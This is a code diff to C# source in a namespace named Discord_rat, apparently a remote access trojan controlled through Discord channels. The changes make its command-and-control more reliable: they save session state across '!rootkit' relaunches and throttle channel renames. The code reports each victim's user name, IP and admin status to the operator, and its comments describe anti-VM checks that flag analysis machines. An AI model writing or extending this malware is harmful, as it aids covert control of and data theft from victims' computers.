@@ -508,24 +508,43 @@ namespace Discord_rat
                 "Microsoft", "Windows");
         }
         /// <summary>
-        /// Channel id this machine used last time, or null. <c>!rootkit</c> relaunches the
+        /// Channel id and tag this machine used last time. <c>!rootkit</c> relaunches the
         /// payload from a new path; without this the new process would open a second
-        /// session-N and the operator's channel would go silent.
+        /// session-N and the operator's channel would go silent. The tag is persisted too so a
+        /// channel that was left offline can be brought back to green on the next launch even
+        /// if the gateway name lookup is slow.
+        ///
+        /// File format is <c>id|State</c>. A file from v1.7.0 or earlier holds a bare id and is
+        /// read as Active, which is what those versions meant.
         /// </summary>
-        private static string LoadSessionChannel()
+        private static string LoadSessionChannel(out SessionState state)
         {
+            state = SessionState.Active;
             string path = Path.Combine(StateDirectory(), "state.dat");
             try
             {
                 if (!File.Exists(path)) return null;
                 string saved = File.ReadAllText(path).Trim();
+                string idPart = saved;
+                int separator = saved.IndexOf('|');
+                if (separator >= 0)
+                {
+                    idPart = saved.Substring(0, separator).Trim();
+                    string statePart = saved.Substring(separator + 1).Trim();
+                    SessionState parsed;
+                    // Enum.TryParse also accepts the numeric form; only the three names are
+                    // written by this process, so a digit here means a hand-edited file
+                    if (statePart.Length == 0 || char.IsDigit(statePart[0])) return DiscardStateFile(path);
+                    if (!Enum.TryParse(statePart, true, out parsed)) return DiscardStateFile(path);
+                    state = parsed;
+                }
                 // a channel id is a Discord snowflake: digits only. Anything else is a
                 // truncated or hand-edited file and gets dropped rather than reused.
-                foreach (char c in saved)
+                foreach (char c in idPart)
                 {
                     if (!char.IsDigit(c)) return DiscardStateFile(path);
                 }
-                return saved.Length == 0 ? null : saved;
+                return idPart.Length == 0 ? null : idPart;
             }
             catch (Exception)
             {
@@ -545,13 +564,20 @@ namespace Discord_rat
             }
             return null;
         }
-        /// <summary>Best-effort write; a read-only profile must not stop the session.</summary>
-        private static void SaveSessionChannel(string channelId)
+        /// <summary>Best-effort write of the channel and its tag; a read-only profile must not stop the session.</summary>
+        private static void SaveSessionChannel(string channelId, SessionState state)
         {
+            if (string.IsNullOrEmpty(channelId) || channelId == "unset") return;
             try
             {
                 Directory.CreateDirectory(StateDirectory());
-                File.WriteAllText(Path.Combine(StateDirectory(), "state.dat"), channelId);
+                string path = Path.Combine(StateDirectory(), "state.dat");
+                string temp = path + ".tmp";
+                // write beside the target and swap, so a power loss during the write leaves the
+                // previous state intact instead of a half written line
+                File.WriteAllText(temp, channelId + "|" + state.ToString());
+                if (File.Exists(path)) File.Replace(temp, path, null);
+                else File.Move(temp, path);
             }
             catch (Exception error)
             {
@@ -713,7 +739,8 @@ namespace Discord_rat
             }
             // reuse this machine's previous channel when it still exists in the guild; that is
             // what keeps !rootkit's relaunched copy on the operator's channel
-            string savedChannel = LoadSessionChannel();
+            SessionState savedState;
+            string savedChannel = LoadSessionChannel(out savedState);
             if (savedChannel != null && existingChannels.ContainsKey(savedChannel))
             {
                 string existingName = existingChannels[savedChannel];
@@ -722,14 +749,25 @@ namespace Discord_rat
                 {
                     sessionNumber = savedNumber;
                 }
-                // the tag has to describe this launch, not the last one: a channel left behind
-                // by !exit becomes green, and a channel left yellow by a launch that has since
-                // proved itself is promoted on the spot
                 SessionState current = StateFromName(existingName);
                 bool suspicious = AntiVm.IsSuspiciousEnvironment();
-                SessionState desired = suspicious ? SessionState.Suspicious : SessionState.Active;
-                // the field has to match the tag even when no rename is needed, otherwise the
-                // promotion timer reads the default Active and never fires
+                // The tag describes this launch. An offline channel is always brought back to
+                // green, even on a host that still looks suspicious, because the operator just
+                // launched the payload. A green channel is never demoted to yellow: a sudden
+                // power loss leaves it green and that is the state the operator expects.
+                SessionState desired;
+                if (current == SessionState.Inactive || savedState == SessionState.Inactive)
+                {
+                    desired = SessionState.Active;
+                }
+                else if (current == SessionState.Active)
+                {
+                    desired = SessionState.Active;
+                }
+                else
+                {
+                    desired = suspicious ? SessionState.Suspicious : SessionState.Active;
+                }
                 sessionState = desired;
                 if (current != desired)
                 {
@@ -742,6 +780,9 @@ namespace Discord_rat
                         await MarkSessionActive(savedChannel, savedNumber);
                     }
                 }
+                // record the state the channel should carry next boot; a rename that hit the
+                // throttle is retried by the next launch because the channel name is the truth
+                SaveSessionChannel(savedChannel, desired);
                 if (desired == SessionState.Suspicious && savedNumber > 0)
                 {
                     Task promotion = PromoteSuspiciousSession(savedNumber, savedChannel);
@@ -766,10 +807,10 @@ namespace Discord_rat
             {
                 throw new HttpRequestException("could not create a session channel");
             }
-            SaveSessionChannel(new_channel_id);
+            SaveSessionChannel(new_channel_id, sessionState);
             string starting_payload = string.Format(
                 "@everyone \u26D3\uFE0F New session opened session-{0} | User: {1} | IP: {2} | Admin: {3} | Use !startup to add to startup",
-                biggest, Environment.UserName, LocalIPv4(), IsElevated());
+                biggest, SessionDisplayName(), LocalIPv4(), IsElevated());
             await Send_message(new_channel_id, starting_payload, false);
             if (looksSuspicious)
             {
@@ -827,41 +868,89 @@ namespace Discord_rat
             return SessionState.Inactive;
         }
         /// <summary>
-        /// PATCHes the channel name and waits one second for Discord to publish it. The wait is
-        /// the point: the caller is about to kill the process, and a rename that lands after the
-        /// socket closes never reaches the gateway. Total time is bounded by the HTTP timeout.
+        /// Renames the session channel, honoring both Discord limits that apply here: the
+        /// token-wide limiter and the per-channel ceiling of two renames per ten minutes. The
+        /// method never throws: a channel left in the wrong colour is cosmetic and must not
+        /// stop !exit, !shutdown or the promotion timer. Returns true when the PATCH succeeded.
         /// </summary>
-        private static async Task RenameSessionChannel(string channelId, string name)
+        private static async Task<bool> RenameSessionChannel(string channelId, string name, TimeSpan? maxWait = null)
         {
-            if (string.IsNullOrEmpty(channelId) || channelId == "unset") return;
-            try
+            if (string.IsNullOrEmpty(channelId) || channelId == "unset") return false;
+            TimeSpan budget = maxWait ?? TimeSpan.FromMinutes(10);
+            DateTime started = DateTime.UtcNow;
+            if (!await ChannelRenameThrottle.WaitAsync(channelId, budget))
             {
-                string url = "https://discord.com/api/v9/channels/" + channelId;
-                var payload = new Dictionary<object, object> { { "name", name } };
-                // .NET Framework has no HttpClient.PatchAsync, so the request is built by hand
-                using (HttpRequestMessage request = new HttpRequestMessage(new HttpMethod("PATCH"), url))
+                Log("rename skipped: channel rename budget exhausted");
+                return false;
+            }
+            string url = "https://discord.com/api/v9/channels/" + channelId;
+            var payload = new Dictionary<object, object> { { "name", name } };
+            for (int attempt = 0; attempt < 2; attempt++)
+            {
+                try
                 {
-                    request.Content = new StringContent(DictionaryToJson(payload),
-                        Encoding.UTF8, "application/json");
-                    await DiscordLimiter.WaitAsync();
-                    using (HttpResponseMessage response = await Http.SendAsync(request))
+                    // .NET Framework has no HttpClient.PatchAsync, so the request is built by hand
+                    using (HttpRequestMessage request = new HttpRequestMessage(new HttpMethod("PATCH"), url))
                     {
-                        DiscordLimiter.Observe(response);
-                        // the body is irrelevant; reading it releases the connection
-                        await response.Content.ReadAsStringAsync();
-                        if (!response.IsSuccessStatusCode)
+                        request.Content = new StringContent(DictionaryToJson(payload),
+                            Encoding.UTF8, "application/json");
+                        await DiscordLimiter.WaitAsync();
+                        using (HttpResponseMessage response = await Http.SendAsync(request))
                         {
-                            Log("rename status " + (int)response.StatusCode);
-                            return;
+                            string body = await response.Content.ReadAsStringAsync();
+                            // the rename bucket is stricter than the global one, so it gets a
+                            // full second of padding instead of the default half second
+                            DiscordLimiter.Observe(response, 1000);
+                            if ((int)response.StatusCode == 429)
+                            {
+                                double retryAfter = RetryAfterSeconds(body);
+                                TimeSpan wait = TimeSpan.FromSeconds(retryAfter + 1);
+                                Log("rename rate limited, retry after " + wait.TotalSeconds.ToString("0.0") + "s");
+                                if (DateTime.UtcNow - started + wait > budget)
+                                {
+                                    Log("rename skipped: rate limit wait exceeds budget");
+                                    return false;
+                                }
+                                await Task.Delay(wait);
+                                continue;
+                            }
+                            if (!response.IsSuccessStatusCode)
+                            {
+                                Log("rename status " + (int)response.StatusCode);
+                                return false;
+                            }
+                            return true;
                         }
                     }
                 }
+                catch (Exception error)
+                {
+                    // a channel left in the wrong colour is cosmetic; the caller must still exit
+                    Log("rename failed: " + error.Message);
+                    return false;
+                }
             }
-            catch (Exception error)
+            return false;
+        }
+        /// <summary>Reads retry_after from a 429 body; one second when the body is not JSON.</summary>
+        private static double RetryAfterSeconds(string body)
+        {
+            try
             {
-                // a channel left in the wrong colour is cosmetic; the caller must still exit
-                Log("rename failed: " + error.Message);
+                Dictionary<object, object> json = JsonToDictionary(body);
+                object value;
+                if (json.TryGetValue("retry_after", out value))
+                {
+                    double seconds;
+                    if (double.TryParse(Convert.ToString(value), System.Globalization.NumberStyles.Float,
+                        System.Globalization.CultureInfo.InvariantCulture, out seconds)) return seconds;
+                }
             }
+            catch (Exception)
+            {
+                // fall through to the default
+            }
+            return 1.0;
         }
         /// <summary>Marks the channel offline. Call before anything that stops the process.</summary>
         private static async Task MarkSessionInactive()
@@ -872,7 +961,11 @@ namespace Discord_rat
             try
             {
                 sessionState = SessionState.Inactive;
-                await RenameSessionChannel(ChannelId, FormatSessionChannel(sessionNumber, SessionState.Inactive));
+                // five seconds is enough for a normal PATCH; a throttled rename is skipped
+                // rather than holding !shutdown or !restart for the full ten minute window
+                await RenameSessionChannel(ChannelId, FormatSessionChannel(sessionNumber, SessionState.Inactive),
+                    TimeSpan.FromSeconds(5));
+                SaveSessionChannel(ChannelId, SessionState.Inactive);
                 await Task.Delay(1000);
             }
             catch (Exception error)
@@ -891,6 +984,7 @@ namespace Discord_rat
             if (number <= 0) return;
             sessionState = SessionState.Active;
             await RenameSessionChannel(channelId, FormatSessionChannel(number, SessionState.Active));
+            SaveSessionChannel(channelId, SessionState.Active);
         }
         /// <summary>
         /// Marks the channel suspicious. The tag says "this host might be an analysis machine"
@@ -901,6 +995,7 @@ namespace Discord_rat
             if (number <= 0) return;
             sessionState = SessionState.Suspicious;
             await RenameSessionChannel(channelId, FormatSessionChannel(number, SessionState.Suspicious));
+            SaveSessionChannel(channelId, SessionState.Suspicious);
         }
         /// <summary>
         /// The 30 minute promotion. A payload that survives half an hour on a host is not a
@@ -2477,6 +2572,59 @@ namespace Discord_rat
         public static readonly HttpClient Http = new HttpClient();
 
         /// <summary>
+        /// Discord allows two channel renames per ten minutes per channel. The token limiter
+        /// guards the account as a whole; this guard is per channel, because a burst of session
+        /// starts and exits would otherwise spend the rename budget and collect 429s.
+        /// </summary>
+        internal static class ChannelRenameThrottle
+        {
+            /// <summary>Renames Discord accepts inside one window.</summary>
+            private const int MaxPerWindow = 2;
+            /// <summary>Discord's per-channel rename window.</summary>
+            private static readonly TimeSpan Window = TimeSpan.FromMinutes(10);
+            private static readonly object Gate = new object();
+            private static readonly Dictionary<string, Queue<DateTime>> History =
+                new Dictionary<string, Queue<DateTime>>();
+
+            /// <summary>
+            /// Reserves one rename slot for this channel, waiting while both slots are still in
+            /// the window. False means the wait would exceed <paramref name="maxWait"/>: the
+            /// caller logs and moves on instead of blocking shutdown for ten minutes.
+            /// </summary>
+            public static async Task<bool> WaitAsync(string channelId, TimeSpan maxWait)
+            {
+                DateTime started = DateTime.UtcNow;
+                while (true)
+                {
+                    TimeSpan delay;
+                    lock (Gate)
+                    {
+                        Queue<DateTime> slots;
+                        if (!History.TryGetValue(channelId, out slots))
+                        {
+                            slots = new Queue<DateTime>();
+                            History[channelId] = slots;
+                        }
+                        DateTime now = DateTime.UtcNow;
+                        while (slots.Count > 0 && now - slots.Peek() >= Window)
+                        {
+                            slots.Dequeue();
+                        }
+                        if (slots.Count < MaxPerWindow)
+                        {
+                            slots.Enqueue(now);
+                            return true;
+                        }
+                        delay = Window - (now - slots.Peek());
+                    }
+                    if (DateTime.UtcNow - started + delay > maxWait) return false;
+                    if (delay < TimeSpan.FromMilliseconds(1)) delay = TimeSpan.FromMilliseconds(1);
+                    await Task.Delay(delay);
+                }
+            }
+        }
+
+        /// <summary>
         /// Client side rate limiting for one bot token. Discord publishes three headers on every
         /// REST response: how many requests are left in the current bucket, when the bucket
         /// resets, and which bucket it was. The limiter reads them and holds every request back
@@ -2543,6 +2691,15 @@ namespace Discord_rat
             /// </summary>
             public static void Observe(HttpResponseMessage response)
             {
+                Observe(response, BufferMs);
+            }
+
+            /// <summary>
+            /// Same as the one argument form with a caller chosen buffer. The rename bucket uses
+            /// a full second because Discord enforces it separately from the global bucket.
+            /// </summary>
+            public static void Observe(HttpResponseMessage response, int bufferMs)
+            {
                 if (response == null) return;
                 try
                 {
@@ -2557,7 +2714,7 @@ namespace Discord_rat
                         if ((int)response.StatusCode != 429) return;
                         resetAfter = 1.0;
                     }
-                    DateTime until = DateTime.UtcNow.AddMilliseconds(resetAfter * 1000 + BufferMs);
+                    DateTime until = DateTime.UtcNow.AddMilliseconds(resetAfter * 1000 + bufferMs);
                     lock (Gate)
                     {
                         if (until > resumeAt) resumeAt = until;
